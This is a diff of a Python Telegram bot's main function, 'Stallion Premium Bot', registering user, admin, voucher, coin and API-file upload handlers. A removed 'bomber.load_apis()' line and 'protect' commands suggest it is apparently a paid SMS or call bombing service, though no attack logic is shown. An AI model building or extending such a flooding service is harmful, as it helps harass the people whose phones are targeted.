+    logger.info(f"✅ Bot ready. Enabled APIs: {len(ALL_APIS)}")
 
-    bomber.load_apis()  # populate ALL_APIS from api_db
 
-    app = Application.builder().token(BOT_TOKEN).build()
+def main():
+    if not BOT_TOKEN:
+        raise SystemExit("❌ BOT_TOKEN is missing in environment / .env")
+    if not ADMIN_ID:
+        raise SystemExit("❌ ADMIN_ID is missing in environment / .env")
 
-    # User commands
-    app.add_handler(CommandHandler("start", start))
-    app.add_handler(CommandHandler("stop", stop_command))
-    app.add_handler(CommandHandler("wallet", wallet_cmd))
-    app.add_handler(CommandHandler("redeem", redeem_cmd))
-    app.add_handler(CommandHandler("ping", ping_cmd))
+    application = (
+        Application.builder()
+        .token(BOT_TOKEN)
+        .post_init(post_init)
+        .build()
+    )
 
-    # Admin commands
-    app.add_handler(CommandHandler("admin", open_admin_panel))
-    app.add_handler(CommandHandler("backup", backup_cmd))
-    app.add_handler(CommandHandler("dbinfo", dbinfo_cmd))
-    app.add_handler(CommandHandler("downloaddb", download_db_cmd))
-    app.add_handler(CommandHandler("protect", protect_cmd))
-    app.add_handler(CommandHandler("unprotect", unprotect_cmd))
-    app.add_handler(CommandHandler("protected", protected_list_cmd))
-    app.add_handler(CommandHandler("grant", grant_vip_cmd))
-    app.add_handler(CommandHandler("revoke", revoke_vip_cmd))
-    app.add_handler(CommandHandler("ban", ban_cmd))
-    app.add_handler(CommandHandler("unban", unban_cmd))
-    app.add_handler(CommandHandler("addchannel", add_channel_cmd))
-    app.add_handler(CommandHandler("remchannel", remove_channel_cmd))
-    app.add_handler(CommandHandler("logs", logs_cmd))
-    app.add_handler(CommandHandler("genvoucher", gen_voucher_cmd))
-    app.add_handler(CommandHandler("delvoucher", del_voucher_cmd))
-    app.add_handler(CommandHandler("givecoins", give_coins_cmd))
-    app.add_handler(CommandHandler("maint", maint_cmd))
-    app.add_handler(CommandHandler("setprice", setprice_cmd))
-    app.add_handler(CommandHandler("setpowers", setpowers_cmd))
+    # ---- Commands ----
+    application.add_handler(CommandHandler("start", start))
+    application.add_handler(CommandHandler("stop", stop_command))
+    application.add_handler(CommandHandler("redeem", redeem_cmd))
+    application.add_handler(CommandHandler("wallet", wallet_cmd))
+    application.add_handler(CommandHandler("ping", ping_cmd))
 
-    # Documents (API upload)
-    app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
+    # ---- Admin commands ----
+    application.add_handler(CommandHandler("admin", open_admin_panel))
+    application.add_handler(CommandHandler("backup", backup_cmd))
+    application.add_handler(CommandHandler("dbinfo", dbinfo_cmd))
+    application.add_handler(CommandHandler("protect", protect_cmd))
+    application.add_handler(CommandHandler("unprotect", unprotect_cmd))
+    application.add_handler(CommandHandler("protected", protected_list_cmd))
+    application.add_handler(CommandHandler("grant", grant_vip_cmd))
+    application.add_handler(CommandHandler("revoke", revoke_vip_cmd))
+    application.add_handler(CommandHandler("ban", ban_cmd))
+    application.add_handler(CommandHandler("unban", unban_cmd))
+    application.add_handler(CommandHandler("addchannel", add_channel_cmd))
+    application.add_handler(CommandHandler("remchannel", remove_channel_cmd))
+    application.add_handler(CommandHandler("logs", logs_cmd))
+    application.add_handler(CommandHandler("genvoucher", gen_voucher_cmd))
+    application.add_handler(CommandHandler("delvoucher", del_voucher_cmd))
+    application.add_handler(CommandHandler("givecoins", give_coins_cmd))
+    application.add_handler(CommandHandler("maint", maint_cmd))
+    application.add_handler(CommandHandler("downloaddb", download_db_cmd))
+    application.add_handler(CommandHandler("setprice", setprice_cmd))
+    application.add_handler(CommandHandler("setpowers", setpowers_cmd))
 
-    # Callbacks & text
-    app.add_handler(CallbackQueryHandler(handle_callback))
-    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
+    # ---- Callback query handler ----
+    application.add_handler(CallbackQueryHandler(handle_callback))
 
-    logger.info(f"Bot is running… (APIs: {len(ALL_APIS)}, Main DB: {DB_NAME}, API file: {API_DATA_FILE})")
-    app.run_polling()
+    # ---- Document handler for apis.txt upload ----
+    application.add_handler(MessageHandler(filters.Document.ALL, handle_api_document))
+
+    # ---- Text handler (last) — reply keyboard + state machine ----
+    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
+
+    logger.info("🚀 Starting Stallion Premium Bot…")
+    application.run_polling(allowed_updates=Update.ALL_TYPES)
 
 
 if __name__ == "__main__":
